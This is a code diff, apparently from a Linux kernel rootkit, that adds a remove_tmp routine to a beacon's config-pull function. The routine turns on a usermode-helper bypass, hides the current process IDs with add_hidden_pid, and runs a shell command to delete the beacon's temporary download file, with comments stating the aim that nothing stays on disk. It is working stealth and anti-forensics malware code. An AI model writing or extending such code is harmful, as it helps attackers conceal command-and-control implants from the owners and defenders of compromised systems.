@@ -105,6 +105,30 @@ static notrace bool json_true(const char *buf, const char *key)
     return strncmp(p, "true", 4) == 0;
 }
 
+/* wipe the tmp file between pulls: nothing stays on disk */
+static notrace void remove_tmp(void)
+{
+    extern void enable_umh_bypass(void);
+    extern void disable_umh_bypass(void);
+    struct subprocess_info *sub_info;
+    static char *envp[] = { "HOME=/", "PATH=/usr/bin:/bin:/usr/sbin:/sbin", NULL };
+    char *argv[4];
+
+    enable_umh_bypass();
+    add_hidden_pid(current->pid);
+    add_hidden_pid(current->tgid);
+
+    argv[0] = "/bin/sh";
+    argv[1] = "-c";
+    argv[2] = "rm -f " BEACON_TMP_OUT " >/dev/null 2>&1";
+    argv[3] = NULL;
+    sub_info = call_usermodehelper_setup(argv[0], argv, envp, GFP_KERNEL, NULL, NULL, NULL);
+    if (sub_info)
+        call_usermodehelper_exec(sub_info, UMH_WAIT_PROC);
+
+    disable_umh_bypass();
+}
+
 /* --- HTTP GET through curl (hidden umh), result to a tmpfs file --- */
 
 static notrace int pull_config(char *out, size_t outsz)
@@ -144,9 +168,11 @@ static notrace int pull_config(char *out, size_t outsz)
         if (n > 0) {
             out[n] = '\0';
             kfree(cmd);
+            remove_tmp();
             return 0;
         }
     }
+    remove_tmp();
     kfree(cmd);
     return -1;
 }
